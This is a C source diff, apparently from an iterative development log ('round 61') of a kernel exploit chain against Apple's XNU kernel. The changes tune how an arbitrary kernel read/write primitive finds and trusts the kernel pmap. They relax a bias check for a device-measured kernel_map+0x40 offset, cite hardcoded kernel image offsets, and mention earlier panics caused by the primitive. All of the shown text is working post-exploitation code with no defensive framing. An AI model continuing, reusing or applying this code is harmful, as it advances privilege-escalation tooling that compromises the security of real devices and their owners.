@@ -233,9 +233,18 @@ static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t kernel_base,
     // pmap_bootstrap before the DRAM allocator exists). Its page is live kernel data
     // — the kernel translates every kernel VA through it. On the allow_image path the
     // tte-in-image refusal below is therefore waived; EVERY other check still applies
-    // (tte kernel VA, ttep a DRAM PA, 64B alignment, 16K bias, plus the bias
-    // cross-check against the self pmap measured this boot), and the alias walk's own
-    // guard is relaxed only through the verified ds_physmap.allow_image_root flag.
+    // (tte kernel VA, ttep a DRAM PA, 64B alignment, 16K bias), and the alias walk's
+    // own guard is relaxed only through the verified ds_physmap.allow_image_root flag.
+    //
+    // Round 61, device-proven (round-60 log, rc=-106 run): the coherent kernel pair
+    // SURVIVED every structural check but was rejected ONLY by the bias cross-check —
+    // its bias (0xFFFFFFE820000000) does not equal the self pmap's. The image's
+    // VA<->PA offset is iBoot's load placement, not the boot-DRAM phystokv constant,
+    // so the kernel pmap legitimately carries its OWN bias. On the trusted path the
+    // mismatch is logged with both values and the scan proceeds: the FULL alias proof
+    // (table walk + word match at the alias) is the real validator, and a garbage
+    // pair fails it safely (descriptors rejected before any read; dependent table
+    // VAs barred from the image since round 60).
     *why = "candidate inside the kernel image";
     if (ds_in_kernel_image(pmap, kernel_base)) {
         if (!allow_image) { return false; }
@@ -268,9 +277,22 @@ static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t kernel_base,
     // Round 59: when the self pmap already measured the aperture bias this boot, the
     // kernel root must translate with the SAME bias — a stale/garbage (tte, ttep) pair
     // cannot coincide on a measured 64-bit constant.
+    //
+    // Round 61 exception, device-proven (round-60 log, rc=-106 run: the kernel pair
+    // passed every structural check with bias 0xFFFFFFE820000000 and was rejected
+    // ONLY here): the image's VA<->PA offset is iBoot's load placement, not the
+    // boot-DRAM phystokv constant, so the kernel pmap carries its OWN bias. On the
+    // trusted path (allow_image = the verified kernel_map+0x40 candidate) log both
+    // values and proceed — the full alias proof validates the pair, and a garbage
+    // pair fails it safely before any risky read.
     if (expected_bias != 0 && bias != expected_bias) {
-        *why = "bias mismatch vs self pmap";
-        return false;
+        if (!allow_image) {
+            *why = "bias mismatch vs self pmap";
+            return false;
+        }
+        DS_LOG("chain: kernel bias %#llx != self bias %#llx — image offset is its own; "
+               "alias proof validates",
+               (unsigned long long)bias, (unsigned long long)expected_bias);
     }
     *out_bias = bias;
     *why = "ok";
@@ -385,9 +407,12 @@ static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t kernel_base, uint64_t bi
 /// the kernel-map hop is identified by ITS OWN links invariant (kernel map: start
 /// inside the kernel VA range, start < end — vm_map.h:207-212 — the kernel map is
 /// the ONLY map whose links cover kernel VAs), and the pmap hop by the (tte, ttep)
-/// pair plus the full alias proof deciding. Round 59: when the scanned map matches
-/// the FIXED kernel-VM links constants, image-resident pmap candidates are allowed
-/// (the static kernel_pmap) and the root must translate with the self pmap's bias.
+/// pair plus the full alias proof deciding. Round 59/61: when the scanned map matches
+/// the FIXED kernel-VM links constants, the candidate read from the device-proven
+/// kernel_map.pmap offset +0x40 is trusted — image-resident struct reads, an
+/// in-image root, and its OWN aperture bias (the image's VA<->PA offset is iBoot's
+/// placement, not the boot-DRAM phystokv constant) are all allowed; the full alias
+/// proof validates the pair. Candidates at other offsets keep the strict rules.
 static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base,
                                 uint64_t expected_bias, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
@@ -412,16 +437,25 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base,
         for (size_t p = 0; p < ds_map_pmap_count; p++) {
             if (ds_krw_faulted) { return false; }
             const uint64_t pmap = ds_read_ptr_checked(map + ds_map_pmap_candidates[p], "map.pmap");
+            // Round 61 tightening: the image exception (dereferencing an image-resident
+            // candidate, waiving its in-image tte, overriding the self-pmap bias) applies
+            // ONLY to the device-proven kernel_map.pmap offset +0x40 — two boots measured
+            // the static kernel_pmap exactly there. Candidates at the other offsets keep
+            // the strict rules, so a garbage in-image pointer can never be dereferenced
+            // into a segment-gap hole.
+            const bool trusted_image_pmap =
+                kernel_vm_map && ds_map_pmap_candidates[p] == 0x40;
             const char *why = "";
             uint64_t bias = 0;
-            if (!ds_pmap_root_pair_ok(pmap, kernel_base, expected_bias, kernel_vm_map,
+            if (!ds_pmap_root_pair_ok(pmap, kernel_base, expected_bias, trusted_image_pmap,
                                       &bias, &why)) {
                 DS_LOG("chain: kernel pmap@+0x%llx = %#llx rejected (%s)",
                        (unsigned long long)ds_map_pmap_candidates[p],
                        (unsigned long long)pmap, why);
                 continue;
             }
-            if (ds_test_kernel_pmap(pmap, kernel_base, bias, probe_va, kernel_vm_map, out)) { return true; }
+            if (ds_test_kernel_pmap(pmap, kernel_base, bias, probe_va,
+                                    trusted_image_pmap, out)) { return true; }
         }
     }
     return false;
@@ -437,7 +471,10 @@ static bool ds_find_kernel_pmap(uint64_t self_task, uint64_t kernel_base,
     //
     // The kernel image stays no-read EXCEPT for one round-59 targeted read: the
     // static kernel_pmap behind kernel_map+0x40, allowed only after the map matched
-    // the fixed kernel-VM links constants. Everything else holds: the queue head is
+    // the fixed kernel-VM links constants (round 61: trusted for its OWN aperture
+    // bias as well — the image's VA<->PA offset is iBoot's load placement, not
+    // gVirtBase-gPhysBase; the full alias proof validates the pair). Everything else
+    // holds: the queue head is
     // a static object in the image (device-proven at kernel_base + 0x24F84F8) and
     // image pages have unmapped holes, while the primitive is not fault-safe —
     // rounds 54/55 panicked ("Unexpected fault in kernel static region") on a
